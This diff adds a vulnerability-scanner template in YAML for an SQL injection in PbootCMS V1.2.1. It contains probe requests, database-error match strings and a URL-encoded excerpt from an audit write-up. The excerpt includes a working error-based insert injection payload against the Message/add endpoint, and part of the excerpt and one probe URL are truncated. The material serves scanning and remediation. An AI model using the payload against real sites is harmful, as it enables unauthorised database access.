@@ -1,0 +1,101 @@
+Id:
+VulnIde: 'vuln-Tss-4014'
+Name: 'PbootCMS代码审计全过程之三-漏洞测试-sql注入'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/cms/PbootCMS-V1.2.1/index.php/Form/add?fcode=2'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/cms/PbootCMS-V1.2.1/index.php/Index?ext_price%3D1/**/and/**/updatexml'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】PbootCMS代码审计全过程之三-漏洞测试-sql注入
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Ch1 id="FAMM9"%3E0x08 前台home模块注入漏洞%3C/h1%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="kvPHz"%3E0x08.1 在线留言处insert  sql注入%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch3 id="75gzk"%3E0x08.1.2 漏洞演示%3C/h3%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E注：我本地测试的所以我把验证验证码那一步关闭了=-=，实战中请自己加上验证码%3C/p%3E%3Cp%3E
+  %3Cimg src="/ueditor/php/upload/image/20231230/1703937844676301.png" title="PbootCMS代码审计全过程之三-漏洞测试-sql注入" alt="1563967526388-26b9b55c-688b-4e0f-842f-9df4cc08cf0f.png"%3E%3C/img%3E
+  %3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3Eurl:http://127.0.0.1/cms/PbootCMS-V1.2.1/index.php/Message/add
+  post:
+   contacts[content`,`create_time`,`update_time`) VALUES ('1', '1' ,1 and updatexml(1,concat(0x3a,user()),1) );-- a] = 1111
+   content = 1111
+   mobile = 1111%3C/pre%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E
+  %3Cimg src="/ueditor/php/upload/image/20231230/1703937845522598.png" title="PbootCMS代码审计全过程之三-漏洞测试-sql注入" alt="1563967526422-077970b9-c6bd-4341-9a09-acf495e53479.png"%3E%3C/img%3E
+  %3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch3 id="aVRl8"%3E0x08.1.2 漏洞解读%3C/h3%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E路径：PbootCMS-V1.2.1\apps\home\controller\MessageController.php%3C/p%3E%3Cp%3E方法：add(%3C/p%3E%3Cp%
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-2195）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=102195
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: PbootCMS代码审计全过程之三-漏洞测试-sql注入
+    Description: |
+      【语料描述】PbootCMS代码审计全过程之三-漏洞测试-sql注入
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Ch1 id="FAMM9"%3E0x08 前台home模块注入漏洞%3C/h1%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="kvPHz"%3E0x08.1 在线留言处insert  sql注入%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch3 id="75gzk"%3E0x08.1.2 漏洞演示%3C/h3%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E注：我本地测试的所以我把验证验证码那一步关闭了=-=，实战中请自己加上验证码%3C/p%3E%3Cp%3E
+      %3Cimg src="/ueditor/php/upload/image/20231230/1703937844676301.png" title="PbootCMS代码审计全过程之三-漏洞测试-sql注入" alt="1563967526388-26b9b55c-688b-4e0f-842f-9df4cc08cf0f.png"%3E%3C/img%3E
+      %3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3Eurl:http://127.0.0.1/cms/PbootCMS-V1.2.1/index.php/Message/add
+      post:
+       contacts[content`,`create_time`,`update_time`) VALUES ('1', '1' ,1 and updatexml(1,concat(0x3a,user()),1) );-- a] = 1111
+       content = 1111
+       mobile = 1111%3C/pre%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E
+      %3Cimg src="/ueditor/php/upload/image/20231230/1703937845522598.png" title="PbootCMS代码审计全过程之三-漏洞测试-sql注入" alt="1563967526422-077970b9-c6bd-4341-9a09-acf495e53479.png"%3E%3C/img%3E
+      %3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch3 id="aVRl8"%3E0x08.1.2 漏洞解读%3C/h3%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E路径：PbootCMS-V1.2.1\apps\home\controller\MessageController.php%3C/p%3E%3Cp%3E方法：add(%3C/p%3E%3Cp%
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-2195）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-2195)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-2195). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
